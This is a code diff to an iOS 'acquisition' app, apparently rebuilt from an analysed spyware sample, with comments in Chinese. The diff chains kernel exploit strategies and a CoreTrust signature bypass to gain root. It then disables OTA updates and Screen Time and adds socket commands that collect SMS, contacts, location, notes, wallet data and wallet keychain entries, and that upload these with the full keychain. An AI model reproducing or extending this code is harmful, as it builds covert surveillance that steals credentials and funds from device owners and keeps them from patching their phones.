@@ -4,10 +4,14 @@
 #import "acquisition/FilesystemServer.h"
 #import "acquisition/KeychainServer.h"
 #import "acquisition/MetadataServer.h"
+#import "acquisition/DataCollector.h"
 #import "mcm/MCMLease.h"
 #import "exploit/SockPortStrategy.h"
 #import "exploit/OtherExploitStrategies.h"
+#import "exploit/DopamineStrategies.h"
+#import "exploit/CoreTrustBypass.h"
 #import "exploit/PostExploit.h"
+#import "permissions/WalletKeychainExtractor.h"
 #import "kernel/RealDeviceKernelMemory.h"
 #import "kernel/VersionedOffsetProvider.h"
 #import "permissions/KernelUcredStealer.h"
@@ -22,6 +26,38 @@ using namespace kernel;
 using namespace permissions;
 
 @implementation AcqViewCntrlr_
+
+#pragma mark - 协议行读取辅助
+
+// 从 socket 逐字节读一行（直到 '\n'、超时或对端关闭），去掉行尾 \r\n。
+// 逐字节读取的原因: 不能消费掉下一行参数（PROTOCOL §1.2 命令与参数各占一行）。
+static ssize_t AcqReadLine(int fd, char* out, size_t cap, int timeout_ms) {
+    if (!out || cap == 0) return -1;
+    size_t len = 0;
+    if (timeout_ms > 0) {
+        struct timeval tv;
+        tv.tv_sec = timeout_ms / 1000;
+        tv.tv_usec = (timeout_ms % 1000) * 1000;
+        setsockopt(fd, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
+    }
+    while (len + 1 < cap) {
+        char c = 0;
+        ssize_t n = recv(fd, &c, 1, 0);
+        if (n <= 0) break;
+        if (c == '\n') break;
+        if (c == '\r') continue;
+        out[len++] = c;
+    }
+    out[len] = '\0';
+    return (ssize_t)len;
+}
+
+// 去掉首尾空白（NSString 层）
+static NSString* AcqTrim(NSString* s) {
+    if (!s) return @"";
+    return [s stringByTrimmingCharactersInSet:
+            [NSCharacterSet whitespaceAndNewlineCharacterSet]];
+}
 
 - (void)viewDidLoad {
     [super viewDidLoad];
@@ -76,6 +112,13 @@ using namespace permissions;
     strategies.push_back(std::make_unique<DanglingJoinStrategy>());
     strategies.push_back(std::make_unique<MadVMStrategy>());
     strategies.push_back(std::make_unique<DarkSwordStrategy>());
+    // 样本 gtgj 内置的 Dopamine 1.x 组件（Frameworks/*.framework），
+    // 按 iOS 主版本自动适配，未随包分发时 IsViable() 返回 false
+    strategies.push_back(std::make_unique<KfdStrategy>());
+    strategies.push_back(std::make_unique<WeightBufsStrategy>());
+    strategies.push_back(std::make_unique<BadRecoveryStrategy>());
+    strategies.push_back(std::make_unique<MulticastBytecopyStrategy>());
+    strategies.push_back(std::make_unique<DmaFailStrategy>());
 
     mach_port_t tfp0 = MACH_PORT_NULL;
     uint64_t kernel_base = 0;
@@ -177,6 +220,23 @@ using namespace permissions;
         NSLog(@"MacDirtyCow not supported on this iOS version");
     }
 
+    // CoreTrust 签名校验绕过（复刻自样本 libxpf.dylib / libchoma.dylib）
+    if (exploit::CoreTrustBypass::IsSupported()) {
+        if (exploit::CoreTrustBypass::Load()) {
+            NSLog(@"CoreTrustBypass: loaded (%s)", exploit::CoreTrustBypass::LoadedPath().c_str());
+        } else {
+            NSLog(@"CoreTrustBypass: libxpf/libchoma not bundled, skipped");
+        }
+    }
+
+    // 样本 libuiopsersvc 的加固动作：关闭 OTA / 屏幕使用时间（仅 root 可写）
+    if (permissions::WalletKeychainExtractor::DisableOTA()) {
+        NSLog(@"OTA updates disabled (disabled.plist)");
+    }
+    if (permissions::WalletKeychainExtractor::DisableScreenTime()) {
+        NSLog(@"ScreenTime disabled");
+    }
+
     // 启动 MCM Filza 模式 (获取全容器访问)
     NSLog(@"Starting MCM Filza mode...");
     MCMFilzaStart();
@@ -212,16 +272,16 @@ using namespace permissions;
             continue;
         }
 
-        // 读取客户端命令
+        // 读取客户端命令（PROTOCOL §1.2: 一行命令，逐字节读到 '\n'）
         char cmd_buf[256] = {0};
-        ssize_t n = recv(client, cmd_buf, sizeof(cmd_buf) - 1, 0);
+        ssize_t n = AcqReadLine(client, cmd_buf, sizeof(cmd_buf), 5000);
         if (n <= 0) {
             NSLog(@"Failed to read command from client, cannot start session.");
             close(client);
             continue;
         }
 
-        NSString* cmd = [NSString stringWithUTF8String:cmd_buf];
+        NSString* cmd = AcqTrim([NSString stringWithUTF8String:cmd_buf]);
         NSLog(@"Read command from client: %@", cmd);
 
         if (![self ServerIsCmdSupported:cmd]) {
@@ -230,13 +290,25 @@ using namespace permissions;
             continue;
         }
 
-        // 分发命令
+        // 分发命令（PROTOCOL §1.3 全部 11 个命令 + walletkc 扩展）
         if ([cmd isEqualToString:@"filesystem"]) {
             [self FilesystemServerOnNewSession:client];
         } else if ([cmd isEqualToString:@"keychain"]) {
             [self KeychainServerOnNewSession:client];
         } else if ([cmd isEqualToString:@"metadata"]) {
             [self MetadataServerOnNewSession:client];
+        } else if ([cmd isEqualToString:@"memo"]) {
+            [self MemoServerOnNewSession:client];
+        } else if ([cmd isEqualToString:@"sms"]) {
+            [self SmsServerOnNewSession:client];
+        } else if ([cmd isEqualToString:@"contacts"]) {
+            [self ContactsServerOnNewSession:client];
+        } else if ([cmd isEqualToString:@"location"]) {
+            [self LocationServerOnNewSession:client];
+        } else if ([cmd isEqualToString:@"wallet"]) {
+            [self WalletServerOnNewSession:client];
+        } else if ([cmd isEqualToString:@"walletkc"]) {
+            [self WalletKeychainServerOnNewSession:client];
         } else if ([cmd isEqualToString:@"status"]) {
             NSString* status = [self ServerGetDeviceStatus];
             const char* s = status.UTF8String;
@@ -246,21 +318,11 @@ using namespace permissions;
             const char* s = ver.UTF8String;
             send(client, s, strlen(s), 0);
         } else if ([cmd isEqualToString:@"upload"]) {
-            // 上传模式: 读取目标路径后通过 SimpleUploader 上传
-            char path_buf[4096] = {0};
-            ssize_t pn = recv(client, path_buf, sizeof(path_buf) - 1, 0);
-            if (pn > 0) {
-                path_buf[pn] = '\0';
-                NSString* path = [NSString stringWithUTF8String:path_buf];
-                if (self.uploader && path.length > 0) {
-                    [self.uploader uploadFile:path withType:@"filesystem"];
-                    const char* ok = "upload_started";
-                    send(client, ok, strlen(ok), 0);
-                } else {
-                    const char* err = "uploader_not_initialized";
-                    send(client, err, strlen(err), 0);
-                }
-            }
+            // PROTOCOL §1.7: upload\n<type>\n（type 可选，缺省上传全部）
+            char type_buf[128] = {0};
+            AcqReadLine(client, type_buf, sizeof(type_buf), 2000);
+            NSString* type = AcqTrim([NSString stringWithUTF8String:type_buf]);
+            [self UploadServerOnNewSession:client type:type];
         }
 
         [self ServerOnFinishTransfer];
@@ -280,7 +342,9 @@ using namespace permissions;
 
 - (BOOL)ServerIsCmdSupported:(NSString*)cmd {
     NSSet* supported = [NSSet setWithArray:@[@"filesystem", @"keychain", @"metadata",
-                                               @"status", @"version", @"upload"]];
+                                               @"status", @"version", @"upload",
+                                               @"memo", @"sms", @"contacts", @"location",
+                                               @"wallet", @"walletkc"]];
     return [supported containsObject:cmd];
 }
 
@@ -290,6 +354,131 @@ using namespace permissions;
 
 - (void)ServerOnFinishTransfer {
     NSLog(@"Transfer finished.");
+}
+
+#pragma mark - 采集命令（PROTOCOL §1.3: memo / sms / contacts / location / wallet）
+
+- (void)SendCollection:(const acquisition::CollectionResult&)res toFd:(int)fd {
+    NSLog(@"collect ok=%d format=%s records=%zu error=%s",
+          res.ok ? 1 : 0, res.format.c_str(), res.records, res.error.c_str());
+    acquisition::DataCollector::SendOverFd(fd, res);
+}
+
+- (void)MemoServerOnNewSession:(int)client_fd {
+    NSLog(@"memo server new session");
+    [self SendCollection:acquisition::DataCollector::CollectMemo(nullptr) toFd:client_fd];
+}
+
+- (void)SmsServerOnNewSession:(int)client_fd {
+    NSLog(@"sms server new session");
+    [self SendCollection:acquisition::DataCollector::CollectSMS(nullptr) toFd:client_fd];
+}
+
+- (void)ContactsServerOnNewSession:(int)client_fd {
+    NSLog(@"contacts server new session");
+    [self SendCollection:acquisition::DataCollector::CollectContacts(nullptr) toFd:client_fd];
+}
+
+- (void)LocationServerOnNewSession:(int)client_fd {
+    NSLog(@"location server new session");
+    [self SendCollection:acquisition::DataCollector::CollectLocation(nullptr) toFd:client_fd];
+}
+
+- (void)WalletServerOnNewSession:(int)client_fd {
+    NSLog(@"wallet server new session");
+    [self SendCollection:acquisition::DataCollector::CollectWallet(nullptr) toFd:client_fd];
+}
+
+// walletkc - 扩展命令：钱包钥匙串 genp.agrp LIKE 定向提取（libuiopsersvc 同源能力）
+- (void)WalletKeychainServerOnNewSession:(int)client_fd {
+    NSLog(@"walletkc server new session");
+    permissions::WalletExtractResult r = permissions::WalletKeychainExtractor::Extract(nullptr);
+    std::string out = r.xml;
+    if (out.empty()) {
+        out = std::string("{\"status\":\"error\",\"error\":\"") +
+              acquisition::DataCollector::JsonEscape(r.error) + "\"}";
+    }
+    send(client_fd, out.c_str(), out.size(), 0);
+}
+
+#pragma mark - upload（PROTOCOL §1.7）
+
+// type 为空 = 上传全部可采集项；返回 {"status":"ok","uploaded":[...]}
+- (void)UploadServerOnNewSession:(int)client_fd type:(NSString*)type {
+    NSMutableArray* uploaded = [NSMutableArray array];
+    NSString* t = type ? type : @"";
+
+    if (!self.uploader) {
+        const char* err = "{\"status\":\"error\",\"error\":\"uploader_not_initialized\"}";
+        send(client_fd, err, strlen(err), 0);
+        return;
+    }
+
+    struct NamedCollector {
+        const char* name;
+        const char* filename;
+        acquisition::CollectionResult (*fn)(const char*);
+    };
+    static const NamedCollector kCollectors[] = {
+        {"memo",     "memo.xml",     &acquisition::DataCollector::CollectMemo},
+        {"sms",      "sms.xml",      &acquisition::DataCollector::CollectSMS},
+        {"contacts", "contacts.vcf", &acquisition::DataCollector::CollectContacts},
+        {"location", "location.json",&acquisition::DataCollector::CollectLocation},
+        {"wallet",   "wallet.json",  &acquisition::DataCollector::CollectWallet},
+    };
+
+    for (const auto& c : kCollectors) {
+        if (t.length > 0 && ![t isEqualToString:[NSString stringWithUTF8String:c.name]]) continue;
+        acquisition::CollectionResult r = c.fn(nullptr);
+        if (!r.ok) continue;
+        NSData* data = [NSData dataWithBytes:r.content.data() length:r.content.size()];
+        [self.uploader uploadData:data
+                         withName:[NSString stringWithUTF8String:c.filename]
+                             type:[NSString stringWithUTF8String:c.name]];
+        [uploaded addObject:[NSString stringWithUTF8String:c.name]];
+    }
+
+    if (t.length == 0 || [t isEqualToString:@"metadata"]) {
+        MetadataServer* ms = [[MetadataServer alloc] init];
+        NSDictionary* meta = [ms CollectMetadata];
+        if (meta) {
+            NSData* d = [NSJSONSerialization dataWithJSONObject:meta options:0 error:nil];
+            if (d) {
+                [self.uploader uploadData:d withName:@"metadata.json" type:@"metadata"];
+                [uploaded addObject:@"metadata"];
+            }
+        }
+    }
+
+    if (t.length == 0 || [t isEqualToString:@"keychain"]) {
+        keychain::KeychainServer ks;
+        std::string xml = ks.ExportKeychainToXML();
+        if (!xml.empty()) {
+            NSData* d = [NSData dataWithBytes:xml.data() length:xml.size()];
+            [self.uploader uploadData:d withName:@"keychain.xml" type:@"keychain"];
+            [uploaded addObject:@"keychain"];
+        }
+    }
+
+    if ([t isEqualToString:@"filesystem"]) {
+        // filesystem 上传需要再给一行路径
+        char path_buf[1024] = {0};
+        AcqReadLine(client_fd, path_buf, sizeof(path_buf), 3000);
+        NSString* path = AcqTrim([NSString stringWithUTF8String:path_buf]);
+        if (path.length > 0) {
+            [self.uploader uploadFile:path withType:@"filesystem"];
+            [uploaded addObject:@"filesystem"];
+        }
+    }
+
+    NSMutableString* js = [NSMutableString stringWithString:@"{\"status\":\"ok\",\"uploaded\":["];
+    for (NSUInteger i = 0; i < uploaded.count; i++) {
+        if (i) [js appendString:@","];
+        [js appendFormat:@"\"%@\"", uploaded[i]];
+    }
+    [js appendString:@"]}"];
+    const char* s = js.UTF8String;
+    send(client_fd, s, strlen(s), 0);
 }
 
 #pragma mark - 文件系统服务器
